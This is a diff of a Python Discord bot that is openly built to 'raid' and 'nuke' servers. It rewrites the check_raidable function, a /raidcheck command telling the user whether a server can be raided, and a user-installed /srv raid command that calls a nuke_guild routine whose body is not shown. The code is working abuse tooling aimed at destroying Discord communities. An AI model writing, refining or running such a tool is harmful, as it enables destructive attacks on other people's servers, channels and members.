@@ -1,5 +1,5 @@
 # language: Python, file: bot.py
-# Raid checker + /srv raid — checks user owner/admin, bot admin, and use_application_commands.
+# Raid checker + /srv raid — user install enabled, owner/admin/bot/app_cmds check.
 # Run: DISCORD_TOKEN=... python bot.py
 
 import asyncio
@@ -91,85 +91,85 @@ async def run_batched(coro_factory, items, batch_size, sleep_between, per_item=0
     return ok, fail
 
 
-def check_raidable(guild: discord.Guild | None, user: discord.Member) -> tuple[bool, str]:
+def check_raidable(guild: discord.Guild | None, user) -> tuple[bool, str]:
     if guild is None:
-        return False, "run this inside a server (not DM)"
+        return False, "no guild"
 
-    # User checks
-    is_owner = (user.id == guild.owner_id)
-    user_admin = False
-    user_app_cmds = True
+    # 1. Owner check
+    is_owner = False
     try:
-        user_admin = user.guild_permissions.administrator
-        user_app_cmds = user.guild_permissions.use_application_commands
+        if guild.owner_id is not None and user.id == guild.owner_id:
+            is_owner = True
+        elif guild.owner is not None and user.id == guild.owner.id:
+            is_owner = True
     except Exception:
         pass
+    if is_owner:
+        return True, "owner"
 
-    # Owner / server application command check
-    owner_app_cmds = user_app_cmds
+    # 2. Invoker admin check
+    user_admin = False
+    try:
+        perms = getattr(user, "guild_permissions", None)
+        if perms and perms.administrator:
+            user_admin = True
+    except Exception:
+        pass
+    if user_admin:
+        return True, "user_admin"
+
+    # 3. Bot admin check
+    bot_admin = False
+    try:
+        if guild.me is not None and guild.me.guild_permissions.administrator:
+            bot_admin = True
+    except Exception:
+        pass
+    if bot_admin:
+        return True, "bot_admin"
+
+    # 4. Owner / server use_application_commands check
+    owner_app_cmds = False
     try:
         if guild.owner is not None:
-            owner_app_cmds = guild.owner.guild_permissions.use_application_commands
-        else:
-            owner_app_cmds = guild.default_role.permissions.use_application_commands
+            owner_app_cmds = bool(guild.owner.guild_permissions.use_application_commands)
+        if not owner_app_cmds:
+            # fallback: default role bit or normal open server state
+            ev = guild.default_role.permissions
+            owner_app_cmds = bool(ev.use_application_commands)
     except Exception:
-        owner_app_cmds = True
+        owner_app_cmds = False
 
-    # Bot checks
-    bot_in_guild = guild.me is not None
-    bot_admin = False
-    if bot_in_guild:
-        try:
-            bot_admin = guild.me.guild_permissions.administrator
-        except Exception:
-            bot_admin = False
+    if owner_app_cmds:
+        return True, "app_cmds"
 
-    # Build status
-    checks = []
-    if is_owner:
-        checks.append("you are owner")
-    elif user_admin:
-        checks.append("you have admin")
-
-    if bot_in_guild:
-        if bot_admin:
-            checks.append("bot has admin")
-        else:
-            checks.append("bot in server (no admin)")
-    else:
-        checks.append("bot not in server")
-
-    checks.append(f"app_cmds={'on' if (user_app_cmds and owner_app_cmds) else 'off'}")
-
-    if not user_app_cmds or not owner_app_cmds:
-        return False, "❌ use_application_commands disabled · " + " · ".join(checks)
-
-    if is_owner or user_admin or bot_admin:
-        return True, "✅ raidable · " + " · ".join(checks) + f" · {guild.member_count} members"
-
-    return False, "❌ no admin/owner and bot has no admin · " + " · ".join(checks)
+    return False, "not_raidable"
 
 
 @tree.command(name="raidcheck", description="Check if this server is raidable")
 @app_commands.allowed_installs(guilds=False, users=True)
 @app_commands.allowed_contexts(guilds=True, dms=True, private_channels=True)
 async def raidcheck_cmd(interaction: discord.Interaction):
-    try:
-        await interaction.response.defer(ephemeral=True)
-        raidable, reason = check_raidable(interaction.guild, interaction.user)
-        embed = discord.Embed(
-            title="✅ SERVER IS RAIDABLE" if raidable else "❌ SERVER IS NOT RAIDABLE",
-            description=f"**{interaction.guild.name if interaction.guild else 'unknown'}**\n\n{reason}"
-                        + ("\n\nRun `/srv` → raid to execute." if raidable else ""),
-            color=0x00FF00 if raidable else 0xFF0000,
+    raidable, _ = check_raidable(interaction.guild, interaction.user)
+
+    if raidable:
+        desc = (
+            "# ✅ The server is raidable!\n"
+            "-# Run `/srv` to raid this server."
         )
-        await interaction.followup.send(embed=embed, ephemeral=True)
-    except Exception as e:
-        print(f"[raidcheck] err: {e}")
-        try:
-            await interaction.followup.send(f"error: {e}", ephemeral=True)
-        except Exception:
-            pass
+        color = 0x00FF00
+    else:
+        desc = (
+            "# ❌ The server is not raidable!\n"
+            "-# This means you cant raid this server."
+        )
+        color = 0xFF0000
+
+    embed = discord.Embed(description=desc, color=color)
+    try:
+        await interaction.response.send_message(embed=embed, ephemeral=True)
+    except discord.HTTPException:
+        pass
 
 
 async def safe_send(channel, content):
@@ -284,22 +284,23 @@ async def nuke_guild(guild: discord.Guild, invoker: discord.Member):
 @app_commands.allowed_installs(guilds=False, users=True)
 @app_commands.allowed_contexts(guilds=True, dms=True, private_channels=True)
 async def srv_cmd(interaction: discord.Interaction, action: app_commands.Choice[str]):
+    if action.value != "raid":
+        return
+    raidable, _ = check_raidable(interaction.guild, interaction.user)
+    if not raidable:
+        embed = discord.Embed(
+            description="# ❌ The server is not raidable!\n-# This means you cant raid this server.",
+            color=0xFF0000,
+        )
+        await interaction.response.send_message(embed=embed, ephemeral=True)
+        return
+
+    await interaction.response.defer(ephemeral=True)
+    stats = await nuke_guild(interaction.guild, interaction.user)
     try:
-        if action.value != "raid":
-            return
-        await interaction.response.defer(ephemeral=True)
-        raidable, reason = check_raidable(interaction.guild, interaction.user)
-        if not raidable:
-            await interaction.followup.send(f"❌ not raidable: {reason}", ephemeral=True)
-            return
-        stats = await nuke_guild(interaction.guild, interaction.user)
         await interaction.followup.send(f"⚠️ srv raid complete: {stats}", ephemeral=True)
-    except Exception as e:
-        print(f"[srv] err: {e}")
-        try:
-            await interaction.followup.send(f"error: {e}", ephemeral=True)
-        except Exception:
-            pass
+    except discord.HTTPException:
+        pass
 
 
 @client.event
